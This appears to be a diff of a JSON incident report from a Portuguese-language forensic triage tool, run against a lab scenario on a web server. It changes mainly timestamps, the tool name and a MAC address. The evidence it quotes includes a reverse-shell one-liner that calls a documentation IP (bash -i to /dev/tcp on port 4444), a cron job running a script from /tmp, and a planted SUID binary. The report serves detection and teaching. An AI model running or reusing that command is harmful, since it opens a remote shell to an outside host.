@@ -1,8 +1,8 @@
 {
-  "ferramenta": "triagem-forense v1.0.0-dev",
-  "gerado_em_utc": "2026-12-11T18:50:01.922335225Z",
-  "coleta": "srv-web01_INC-2027-001_20261211T185001Z.zip",
-  "linha_de_base": "srv-web01_BASE-2027_20261211T184958Z.zip",
+  "ferramenta": "bemtevi-forense v1.0.0-dev",
+  "gerado_em_utc": "2026-12-11T22:10:19.552029128Z",
+  "coleta": "srv-web01_INC-2027-001_20261211T221019Z.zip",
+  "linha_de_base": "srv-web01_BASE-2027_20261211T221016Z.zip",
   "integridade_ok": true,
   "veredito": "Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.",
   "nivel": "crítica",
@@ -23,7 +23,7 @@
       "evidencias": [
         {
           "arquivo": "persistencia/cron_alvos.jsonl",
-          "trecho": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T18:50:01Z\",\"sha256\":\"51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash -i \u003e\u0026 …"
+          "trecho": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T22:10:18Z\",\"sha256\":\"51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash -i \u003e\u0026 …"
         }
       ],
       "hashes": [
@@ -45,7 +45,7 @@
           "trecho": "/usr/local/bin/triagem-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null"
         }
       ],
-      "horario_utc": "2026-12-11T18:50:01Z",
+      "horario_utc": "2026-12-11T22:10:18Z",
       "arquivos_na_maquina": [
         "/usr/local/bin/triagem-lab-atualiza.sh"
       ],
@@ -84,7 +84,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/suid_sgid.txt",
-          "trecho": "-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid"
+          "trecho": "-rwsr-xr-x root root 39432 2026-12-11 22:10:18.7890377820 /var/tmp/triagem-lab-suid"
         }
       ],
       "arquivos_na_maquina": [
@@ -171,7 +171,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/temporarios.csv",
-          "trecho": "2026-12-11T18:50:00Z  -rwxr-xr-x  /tmp/.triagem-lab/payload.sh  21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
+          "trecho": "2026-12-11T22:10:18Z  -rwxr-xr-x  /tmp/.triagem-lab/payload.sh  21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
         }
       ],
       "arquivos_na_maquina": [
@@ -265,10 +265,10 @@
       "evidencias": [
         {
           "arquivo": "arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite",
-          "trecho": "Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -\u003e /home/labtriagem/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 18:50:01Z"
+          "trecho": "Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -\u003e /home/labtriagem/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 22:10:18Z"
         }
       ],
-      "horario_utc": "2026-12-11T18:50:01.01455Z"
+      "horario_utc": "2026-12-11T22:10:18.819185Z"
     },
     {
       "regra": "web.script_recente",
@@ -281,10 +281,10 @@
       "evidencias": [
         {
           "arquivo": "arquivos/web.csv",
-          "trecho": "/var/www/html/triagem-lab.php | modificado em 2026-12-11 18:50:01Z | 58 bytes | sha256 71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf"
+          "trecho": "/var/www/html/triagem-lab.php | modificado em 2026-12-11 22:10:18Z | 58 bytes | sha256 71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf"
         }
       ],
-      "horario_utc": "2026-12-11T18:50:01Z",
+      "horario_utc": "2026-12-11T22:10:18Z",
       "hashes": [
         "71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf"
       ]
@@ -402,12 +402,12 @@
           "172.17.0.2/16"
         ],
         "flags": "up|broadcast|multicast|running",
-        "mac": "6e:8d:19:fc:2d:26",
+        "mac": "7a:58:1b:dd:61:06",
         "nome": "eth0"
       }
     ],
-    "relogio_local": "2026-12-11T18:50:01.441123747Z",
-    "relogio_utc": "2026-12-11T18:50:01.441123747Z",
+    "relogio_local": "2026-12-11T22:10:19.146823356Z",
+    "relogio_utc": "2026-12-11T22:10:19.146823356Z",
     "so": "linux"
   },
   "artefatos_linux": {
@@ -425,7 +425,7 @@
   },
   "downloads": [
     {
-      "horario_utc": "2026-12-11T18:50:01.01455Z",
+      "horario_utc": "2026-12-11T22:10:18.819185Z",
       "tipo": "download",
       "navegador": "Firefox",
       "usuario": "labtriagem",
@@ -435,7 +435,7 @@
       "destino": "/home/labtriagem/Downloads/ferramenta-lab.sh",
       "bytes": 4096,
       "estado": "concluído",
-      "fim_utc": "2026-12-11T18:50:03.014Z",
+      "fim_utc": "2026-12-11T22:10:20.819Z",
       "arquivo": "arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"
     }
   ],
@@ -459,7 +459,7 @@
   "historia": {
     "passos": [
       {
-        "horario_utc": "2026-12-11T18:50:01Z",
+        "horario_utc": "2026-12-11T22:10:18Z",
         "fase": "Permanência na máquina",
         "fase_id": "persistencia",
         "texto": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh",
@@ -474,7 +474,7 @@
         "fase": "Execução de programas",
         "fase_id": "execucao",
         "texto": "1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm",
-        "detalhe": "2026-12-11T18:50:00Z -rwxr-xr-x /tmp/.triagem-lab/payload.sh 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47",
+        "detalhe": "2026-12-11T22:10:18Z -rwxr-xr-x /tmp/.triagem-lab/payload.sh 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47",
         "severidade": "média",
         "regra": "lnx.arquivos.executaveis_temp",
         "tecnica": "T1074.001"
@@ -492,7 +492,7 @@
         "fase": "Ganho de privilégio",
         "fase_id": "privilegio",
         "texto": "Binário SUID/SGID fora dos diretórios do sistema",
-        "detalhe": "-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid",
+        "detalhe": "-rwsr-xr-x root root 39432 2026-12-11 22:10:18.7890377820 /var/tmp/triagem-lab-suid",
         "severidade": "alta",
         "regra": "lnx.arquivos.suid",
         "tecnica": "T1548.001"
@@ -501,7 +501,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)",
-        "detalhe": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T18:5…",
+        "detalhe": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T22:1…",
         "severidade": "crítica",
         "regra": "ioc.ip"
       },
@@ -576,8 +576,8 @@
       "Ganho de privilégio",
       "Outros indícios"
     ],
-    "inicio_utc": "2026-12-11T18:50:01Z",
-    "fim_utc": "2026-12-11T18:50:01Z",
+    "inicio_utc": "2026-12-11T22:10:18Z",
+    "fim_utc": "2026-12-11T22:10:18Z",
     "lacunas": [
       "Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.",
       "12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.",
@@ -612,7 +612,7 @@
             "trecho": "0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh"
           }
         ],
-        "horario_utc": "2026-12-11T18:50:01.071581941Z",
+        "horario_utc": "2026-12-11T22:10:18.838453201Z",
         "arquivos_na_maquina": [
           "/tmp/.triagem-lab/payload.sh"
         ]
